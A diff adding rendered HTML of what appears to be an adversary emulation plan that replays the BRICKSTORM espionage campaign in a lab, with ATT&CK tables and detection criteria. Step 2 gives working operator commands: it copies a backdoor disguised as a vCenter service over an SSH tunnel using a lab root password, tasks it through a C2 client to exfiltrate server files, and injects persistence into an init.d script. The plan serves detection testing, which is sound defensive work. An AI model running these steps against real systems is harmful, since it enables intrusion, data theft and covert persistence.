+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1021.001</td>
+<td>Remote Services: Remote Desktop Protocol</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>pludlow</code> logs into <code translate="no" v-pre>gigano (10.23.4.104)</code> over RDP</td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary RDPs into victim workstation as <code translate="no" v-pre>pludlow</code></td>
+<td>gigano (10.23.4.104), diplo (10.23.2.103)</td>
+<td>pludlow</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1078.003</td>
+<td>Valid Accounts: Local Accounts</td>
+<td>Linux</td>
+<td>Adversary authenticates to VAMI as <code translate="no" v-pre>root</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary authenticates to VAMI using legitimate credentials for <code translate="no" v-pre>root</code></td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>T1021.004</td>
+<td>Remote Services: SSH</td>
+<td>Linux</td>
+<td>Adversary enables SSH on <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary enables SSH on the vCenter server appliance</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>T1021.004</td>
+<td>Remote Services: SSH</td>
+<td>Linux</td>
+<td>Adversary connects to <code translate="no" v-pre>bronto (10.23.3.102)</code> over SSH</td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary SSHes to <code translate="no" v-pre>bronto (10.23.3.102)</code></td>
+<td>bronto (10.23.3.102), gigano (10.23.4.104)</td>
+<td>pludlow</td>
+<td>-</td>
+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Execution</td>
+<td>T1059.004</td>
+<td>Command and Scripting Interpreter: Unix Shell</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>pludlow</code> Executes bash commands</td>
+<td>Medium</td>
+<td>Early</td>
+<td>Adversary executes bash commands</td>
+<td>gigano (10.23.4.104)</td>
+<td>pludlow</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1078.003</td>
+<td>Valid Accounts: Local Accounts</td>
+<td>Linux</td>
+<td>Adversary SSHes into <code translate="no" v-pre>bronto (10.23.3.102)</code> as <code translate="no" v-pre>pludlow</code></td>
+<td>High</td>
+<td>Early</td>
+<td>Adversary SSHes into <code translate="no" v-pre>bronto (10.23.3.102)</code> as <code translate="no" v-pre>pludlow</code></td>
+<td>bronto (10.23.3.102)</td>
+<td>pludlow</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1572</td>
+<td>Protocol Tunneling</td>
+<td>Linux</td>
+<td>SSH tunnel established between attacker machine port 8022 and <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> port 22, through the vCenter EC2 host <code translate="no" v-pre>bronto (10.23.3.102)</code>.</td>
+<td>High</td>
+<td>Early</td>
+<td>Adversary creates an SSH tunnel between attacker machine port 8022 and <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> port 22, through the vCenter EC2 host <code translate="no" v-pre>bronto (10.23.3.102)</code></td>
+<td>bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66)</td>
+<td>pludlow</td>
+<td>-</td>
+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>T1021.004</td>
+<td>Remote Services: SSH</td>
+<td>Linux</td>
+<td>Adversary connects to <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> over SSH from <code translate="no" v-pre>bronto (10.23.3.102)</code></td>
+<td>Critical</td>
+<td>Early</td>
+<td>Adversary SSHes to <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code></td>
+<td>bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>T1078.003</td>
+<td>Valid Accounts: Local Accounts</td>
+<td>Linux</td>
+<td>Adversary SSHes into <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> as <code translate="no" v-pre>root</code>, from <code translate="no" v-pre>bronto (10.23.3.102)</code></td>
+<td>High</td>
+<td>Early</td>
+<td>Adversary SSHes into <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> as <code translate="no" v-pre>root</code></td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<h2 id="step-2---command-and-control-and-exfiltration">Step 2 - Command and Control and Exfiltration</h2>
+<h3 id="voice-track-1">Voice Track</h3>
+<p>The adversary ingresses the BRICKSTORM Golang backdoor to the Linux workstation
+over Guacamole and then transfers it to the vCenter server appliance VM using
+the previously established SSH tunnel. The adversary then executes BRICKSTORM on
+the server appliance. After delaying execution for 20 minutes, BRICKSTORM
+connects to the adversary&#x27;s C2 server using TLS traffic tunneled through a
+secure websocket and masquerades as legitimate vCenter utilities. The adversary
+then tasks BRICKSTORM to exfiltrate sensitive server files and establish
+persistence via init.d.</p>
+<h3 id="procedures-2">Procedures</h3>
+<ul>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> From your RDP to the Kali Machine, open the file explorer and navigate to
+<code translate="no" v-pre>/opt/kalidev/armory_castle/Resources/payloads</code>. Drag the <code translate="no" v-pre>IndoraptorEvolved</code> binary
+into the Guacamole session to the Linux workstation <code translate="no" v-pre>gigano (10.23.4.104)</code>. You
+should see the file transfer status in the bottom right corner of the Linux
+workstation.</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Open a new bash terminal in the Linux workstation and run the following
+command to transfer the brickstorm backdoor to the vCenter server appliance via
+SCP, using the previously established SSH tunnel.</p>
+<retype-table copy-text="| Destination | Username | Password
+  |  - | - | -
+  | `10.23.3.102` | root | ATT&amp;CKevals1">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Destination</th>
+<th>Username</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code translate="no" v-pre>10.23.3.102</code></td>
+<td>root</td>
+<td>ATT&amp;CKevals1</td>
+</tr>
+</tbody>
+</table>
+</div>
+</retype-table>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">scp -P 8022 /home/pludlow/thinclient_drives/GUACFS/IndoraptorEvolved root@localhost:/etc/sysconfig/vami-httpd</code></pre>
+</doc-codeblock></div>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Return to your SSH session to the vCenter server appliance VM. Run the
+following command to make BRICKSTORM executable and execute it. Wait 20 minutes
+for brickstorm to finish its delay prior to connecting to the C2.</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">chmod +x /etc/sysconfig/vami-httpd;
+/etc/sysconfig/vami-httpd</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">TDeB3xNKg8s07zFQDpUNbCNuxOAk/fJOty3Fxo3sqAADWQJNFvxuG8ngE9128fYLlx6TQzg86CPv02VHbDtm9f1yxXxzJFIGiCuh5/sF
+VguW/bLA+ww3fIle6lFLnNXUNL5NNMoKgKKWIEOAwuGWQES/CqpXnGRyF/AcGEo9VEciXbt5gQ91aBv/sG39FdMFosEIJ099NonOUE6SRQ+W1XrOqwT1+8UDlQOfkDg1
+BL2fZ3E/wmLxojPbYjExG3MssfyLO1p9G53aw6bi5Xia5vhggx7L17hKIVE+KbEBb+V2DUe53xvdGfmk8c+67wpUH4FWSTcEX2cWDgWSmAVHl/J/wDejcRm5BFyXvnQOrdJH1+RxyBjYB9CMgj5bq5/GKYxK/Q==
+r30qjwJuvSb3CAQtlDx1YKV3s46c8CyLzdDsB6/PA33iPD93erW4eaX69wUCLKGDr32nmplDRQI28y85AZbaLkkbroeYtNV3AzNIlODj7jrwFycXI3/jk2RcR3fun6jul9j5dYEkz919VHI9FKvD0P6sOg==
+0yOxa3ztNC8LRKxMvMbDuIlce+UwcNuwtfyjShMGdshU9ToOAlMSgmxjHVzhWAb2TRJx6UA1SvSNLtILmargUMQ9vbE4
+Mn3fj4VVCCJ/6mwceXsjbxAvs1l5EI4MUQ3wyC+L6dYfS65s6aSvMLjqNFG0pcxPmpjYdAkY1X68RQJG/YCnKOXQLMY4smbVSGqwSUqvftt5wuxIxbVNUgX2WkEvRwymLb+MWt3WwTV8iDiCcfRz</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Switch to Kali and confirm that BRICKSTORM beaconed in successfully</p>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Open a new tab in Kali and run the following command to task BRICKSTORM to
+list directory contents within the vCenter server appliance VM.</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/kalidev/clickfix_qilin/Resources/controlServer
+python3 ./evalsC2client.py --set-task e6e6e9ed1378586b9d0530cc5c2f14d3 '{&quot;id&quot;:92, &quot;endpoint&quot;:&quot;list-dir&quot;, &quot;filepath&quot;:&quot;/var/lib/sso/webapps/ROOT/WEB-INF/&quot;}'</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">   [TASK] 2026/07/13 20:55:04 activedirectory-context.xml
+classes
+common-context.xml
+idp-provision-context.xml
+lib
+spring
+sso-admin-context.xml
+sso-common-context.xml
+sso-groupcheck-context.xml
+sso-sameserver-context.xml
+sts-context.xml
+sun-jaxws.xml
+svcaccountmgmt-context.xml
+tokenservice-context.xml
+tomcat-ls.xml
+urlrewrite.xml
+views
+web-habackup.xml
+web.xml
+wsdl</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Run the following command to task BRICKSTORM to exfiltrate server
+configuration files.</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">python3 ./evalsC2client.py --set-task e6e6e9ed1378586b9d0530cc5c2f14d3 '{&quot;id&quot;:92, &quot;endpoint&quot;:&quot;get-file&quot;, &quot;filepath&quot;:&quot;/var/lib/sso/webapps/ROOT/WEB-INF/web.xml&quot;}'</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">   [TASK] 2026/07/13 20:53:34 done</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> In a new bash terminal in kali, confirm the file exfiltration was successful.</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">ls -la /opt/kalidev/clickfix_qilin/Resources/controlServer/files/web.xml</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">-rw-r--r-- 1 root root 41912 Jul 10 19:50 /opt/kalidev/armory_castle/Resources/controlServer/files/web.xml</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+<li>
+<p><span class="docs-emoji">&#x2623;&#xFE0F;</span> Run the following command to task BRICKSTORM to perform persistence by adding
+itself to the  <code translate="no" v-pre>/opt/vmware/etc/init.d/vami-lighttp</code> initialization script</p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-bash"><code v-pre class="language-bash">python3 ./evalsC2client.py --set-task e6e6e9ed1378586b9d0530cc5c2f14d3 '{&quot;id&quot;:15, &quot;args&quot;:&quot;sed -i \&quot;s!export TEXTDOMAIN=vami-lighttp!export TEXTDOMAIN=vami-lighttp\\n/etc/sysconfig/vami-httpd!g\&quot; /opt/vmware/etc/init.d/vami-lighttp&quot;}'</code></pre>
+</doc-codeblock></div>
+<ul>
+<li>
+<p><em><strong>Expected Output</strong></em></p>
+<div class="codeblock-wrapper"><doc-codeblock>
+<pre translate="no" class="language-none"><code v-pre class="language-none">   [TASK] 2026/07/13 20:55:34</code></pre>
+</doc-codeblock></div>
+</li>
+</ul>
+</li>
+</ul>
+<h3 id="reference-tables-1">Reference Tables</h3>
+<retype-table copy-text="| Tactic | Technique ID | Technique Name | Platform | Detection Criteria | Category | Stage | Red Team Activity | Hosts | Users | Source Code Links | Relevant CTI Reports
+|  - | - | - | - | - | - | - | - | - | - | - | -
+| Command and Control | T1105 | Ingress Tool Transfer | Linux | `indoraptorevolved` is written to `/home/pludlow/thinclient_drives/GUACFS/IndoraptorEvolved` | High | Mid | Adversary ingresses `IndoraptorEvolved` to Linux workstation at `/home/pludlow/thinclient_drives/GUACFS/IndoraptorEvolved` | gigano (10.23.4.104), diplo (10.23.2.103) | pludlow | - | -
+| Lateral Movement | T1570 | Lateral Tool Transfer | Linux | BRICKSTORM backdoor written to `/etc/sysconfig/vami-httpd` on `vcenter.islasorna.org (192.168.122.66)` through SCP | Critical | Mid | Adversary transfers BRICKSTORM to `vcenter.islasorna.org (192.168.122.66)` through SCP | bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66), gigano (10.23.4.104) | root, root | - | [2], [3], [4]
+| Defense Evasion | T1036.004 | Masquerading: Masquerade Task or Service | Linux | BRICKSTORM masquerades as legitimate vCenter process `vami-httpd`. | High | Mid | Adversary names BRICKSTORM after a legitimate vCenter process `vami-httpd`. | vcenter.islasorna.org (192.168.122.66) | root | - | [1], [2], [4]
+| Defense Evasion | T1027 | Obfuscated Files or Information | Linux | `vami-httpd` is an obfuscated Golang executable. | High | Mid | Adversary obfuscates `vami-httpd` using Garble. | vcenter.islasorna.org (192.168.122.66) | root | - | [4], [6]
+| Defense Evasion | T1678 | Delay Execution | Linux | `vami-httpd` delays execution by sleeping. | High | Mid | BRICKSTORM delays execution prior to connecting to C2 server `johnhammondmemoirs.net` | vcenter.islasorna.org (192.168.122.66) | root | [delay execution](../Resources/brickstorm/main.go#L28) | [4], [6]
+| Persistence | T1543 | Create or Modify System Process | Linux | `vami-httpd` creates a new child process that takes over for the parent when not running in intended state | High | Mid | BRICKSTORM creates a new child process that takes over for the parent when not running in intended state | vcenter.islasorna.org (192.168.122.66) | root | [main_startNew](../Resources/brickstorm/main.go#L58-L116) | [1]
+| Defense Evasion | T1070.010 | Indicator Removal: Relocate Malware | Linux | `vami-httpd` copies self to a different directory if not running in intended state | High | Mid | BRICKSTORM copies self to a different directory if not running in intended state | vcenter.islasorna.org (192.168.122.66) | root | [main_startNew](../Resources/brickstorm/main.go#L58-L116), [CopySelf](../Resources/brickstorm/util/util.go#L21-L55) | [1], [3]
